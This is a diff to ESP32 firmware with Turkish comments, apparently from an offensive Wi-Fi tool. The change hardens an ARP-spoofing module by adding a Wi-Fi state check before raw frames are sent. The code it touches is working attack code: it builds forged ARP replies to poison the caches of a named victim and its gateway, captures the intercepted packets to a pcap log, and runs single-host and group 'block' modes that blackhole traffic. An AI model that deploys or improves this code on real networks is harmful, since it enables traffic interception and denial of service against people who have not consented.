@@ -15,6 +15,19 @@
 #define MITM_PCAP_SNAPLEN    65535
 #define MITM_PCAP_LINKTYPE   1    
 
+// Donanım Koruması: Wi-Fi STA modu aktif değilse asla ham paket basma (Crash/Panic önleyici)
+static inline bool is_wifi_tx_ready(void) {
+    wifi_mode_t mode;
+    if (esp_wifi_get_mode(&mode) != ESP_OK) return false;
+    if (mode != WIFI_MODE_STA && mode != WIFI_MODE_APSTA) return false;
+    return true;
+}
+
+static inline esp_err_t safe_wifi_internal_tx(wifi_interface_t ifx, void* buffer, uint16_t len) {
+    if (!is_wifi_tx_ready()) return ESP_ERR_INVALID_STATE;
+    return esp_wifi_internal_tx(ifx, buffer, len);
+}
+
 
 #define ETH_HDR_LEN      14
 #define ARP_HDR_LEN      28
@@ -425,32 +438,28 @@ void arp_mitm_loop(void) {
     arp_block_loop_internal();      // Tekil block modu tick'i
     grp_block_loop_internal();      // Grup block modu tick'i
     if (!mitm_active) return;
-
+    if (!is_wifi_tx_ready()) return;
 
     uint32_t now = millis();
 
-    
     if (now - mitm_last_arp_ms >= MITM_ARP_INTERVAL_MS) {
         mitm_last_arp_ms = now;
 
         uint8_t frame[FRAME_LEN];
 
-        
         build_arp_reply(frame,
                         mitm_src_mac,       mitm_cfg.gateway_ip,
                         mitm_cfg.victim_mac, mitm_cfg.victim_ip);
-        esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+        safe_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
 
-        
         build_arp_reply(frame,
                         mitm_src_mac,        mitm_cfg.victim_ip,
                         mitm_cfg.gateway_mac, mitm_cfg.gateway_ip);
-        esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+        safe_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
 
         mitm_stats.arp_sends++;
     }
 
-    
     int drained = 0;
     if (mitm_ring_tail != mitm_ring_head) {
         instance.lockSPI(portMAX_DELAY);
@@ -471,7 +480,6 @@ void arp_mitm_loop(void) {
             mitm_stats.packets_captured++;
             mitm_stats.bytes_captured += entry.len;
 
-            
             detect_protocol(entry.data, entry.len,
                             mitm_stats.last_proto,
                             mitm_stats.last_summary);
@@ -480,7 +488,6 @@ void arp_mitm_loop(void) {
         instance.unlockSPI();
     }
 
-    
     static uint32_t last_flush_pkt = 0;
     if (mitm_stats.packets_captured - last_flush_pkt >= 20) {
         last_flush_pkt = mitm_stats.packets_captured;
@@ -489,10 +496,8 @@ void arp_mitm_loop(void) {
         instance.unlockSPI();
     }
 
-    
     mitm_stats.elapsed_sec = (millis() - mitm_start_ms) / 1000;
 
-    
     static uint32_t last_dbg_ms = 0;
     if (millis() - last_dbg_ms >= 5000) {
         last_dbg_ms = millis();
@@ -531,9 +536,6 @@ void arp_block_start(const ArpMitmConfig& cfg) {
 
     Serial.printf("[BLOCK] Started. Victim: %d.%d.%d.%d\n",
         cfg.victim_ip[0], cfg.victim_ip[1], cfg.victim_ip[2], cfg.victim_ip[3]);
-
-    // İlk paketi loop gönderir (1.5s içinde) — burada göndermeye çalışma,
-    // WiFi state henüz stabil olmayabilir → crash riski var.
 }
 
 void arp_block_stop(void) {
@@ -546,21 +548,20 @@ void arp_block_stop(void) {
 bool arp_block_is_active(void) { return block_active; }
 
 void arp_block_restore(void) {
-    // Hem hedefe hem gateway'e gerçek MAC'leri söyle
-    // 5 kez gönder, önbellekler hızlıca düzelsin
+    if (!is_wifi_tx_ready()) return;
     uint8_t frame[FRAME_LEN];
     for (int i = 0; i < 5; i++) {
         // Gateway'e: "Hedefin gerçek MAC'i bu"
         build_arp_reply(frame,
                         block_cfg.victim_mac,  block_cfg.victim_ip,
                         block_cfg.gateway_mac, block_cfg.gateway_ip);
-        esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+        safe_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
 
         // Hedefe: "Gateway'in gerçek MAC'i bu"
         build_arp_reply(frame,
                         block_cfg.gateway_mac, block_cfg.gateway_ip,
                         block_cfg.victim_mac,  block_cfg.victim_ip);
-        esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+        safe_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
 
         delay(80);
     }
@@ -570,6 +571,7 @@ void arp_block_restore(void) {
 // Block loop — arp_mitm_loop() içinden çağrılır
 void arp_block_loop_internal(void) {
     if (!block_active) return;
+    if (!is_wifi_tx_ready()) return;
     uint32_t now = millis();
     if (now - block_last_arp_ms >= BLOCK_ARP_INTERVAL_MS) {
         block_last_arp_ms = now;
@@ -579,13 +581,13 @@ void arp_block_loop_internal(void) {
         build_arp_reply(frame,
                         mitm_src_mac,        block_cfg.gateway_ip,
                         block_cfg.victim_mac, block_cfg.victim_ip);
-        esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+        safe_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
 
         // Gateway'e sürekli "Ben hedefim" de → internetten gelen paket kaybolur
         build_arp_reply(frame,
                         mitm_src_mac,         block_cfg.victim_ip,
                         block_cfg.gateway_mac, block_cfg.gateway_ip);
-        esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+        safe_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
     }
 }
 
@@ -650,28 +652,30 @@ void arp_block_grp_stop(void) {
     Serial.printf("[GRP BLOCK] Stopped. Total TX: %lu\n", (unsigned long)grp_tx_count);
     Serial.printf("[RESTORE] Restoring ARP cache for %d targets...\n", grp_target_count);
 
-    uint8_t frame[FRAME_LEN];
-    for (int i = 0; i < grp_target_count; i++) {
-        for (int r = 0; r < 3; r++) {
-            // Gateway'e: "Hedefin gerçek MAC'i bu"
-            build_arp_reply(frame,
-                            grp_targets[i].victim_mac, grp_targets[i].victim_ip,
-                            grp_gw_mac,                grp_gw_ip);
-            esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+    if (is_wifi_tx_ready()) {
+        uint8_t frame[FRAME_LEN];
+        for (int i = 0; i < grp_target_count; i++) {
+            for (int r = 0; r < 3; r++) {
+                // Gateway'e: "Hedefin gerçek MAC'i bu"
+                build_arp_reply(frame,
+                                grp_targets[i].victim_mac, grp_targets[i].victim_ip,
+                                grp_gw_mac,                grp_gw_ip);
+                safe_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
 
-            // Hedefe: "Gateway'in gerçek MAC'i bu"
-            build_arp_reply(frame,
-                            grp_gw_mac, grp_gw_ip,
-                            grp_targets[i].victim_mac, grp_targets[i].victim_ip);
-            esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+                // Hedefe: "Gateway'in gerçek MAC'i bu"
+                build_arp_reply(frame,
+                                grp_gw_mac, grp_gw_ip,
+                                grp_targets[i].victim_mac, grp_targets[i].victim_ip);
+                safe_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
 
-            delay(30);
+                delay(30);
+            }
+            Serial.printf("[RESTORE] %d.%d.%d.%d OK\n",
+                grp_targets[i].victim_ip[0], grp_targets[i].victim_ip[1],
+                grp_targets[i].victim_ip[2], grp_targets[i].victim_ip[3]);
         }
-        Serial.printf("[RESTORE] %d.%d.%d.%d OK\n",
-            grp_targets[i].victim_ip[0], grp_targets[i].victim_ip[1],
-            grp_targets[i].victim_ip[2], grp_targets[i].victim_ip[3]);
+        Serial.println("[RESTORE] Network healed successfully.");
     }
-    Serial.println("[RESTORE] Network healed successfully.");
     grp_target_count = 0;
 }
 
@@ -682,6 +686,7 @@ uint32_t arp_block_grp_tx_count(void)  { return grp_tx_count; }
 // arp_mitm_loop() içinden çağrılır
 static void grp_block_loop_internal(void) {
     if (!grp_block_active || grp_target_count == 0) return;
+    if (!is_wifi_tx_ready()) return;
 
     uint32_t now = millis();
     if (now - grp_last_arp_ms < GRP_BLOCK_PERIOD_MS) return;
@@ -693,13 +698,13 @@ static void grp_block_loop_internal(void) {
         build_arp_reply(frame,
                         mitm_src_mac,              grp_gw_ip,
                         grp_targets[i].victim_mac, grp_targets[i].victim_ip);
-        esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+        safe_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
 
         // Gateway'e: "Ben hedefim" → internetten gelen paket kaybolur
         build_arp_reply(frame,
                         mitm_src_mac, grp_targets[i].victim_ip,
                         grp_gw_mac,   grp_gw_ip);
-        esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+        safe_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
 
         grp_tx_count++;
 
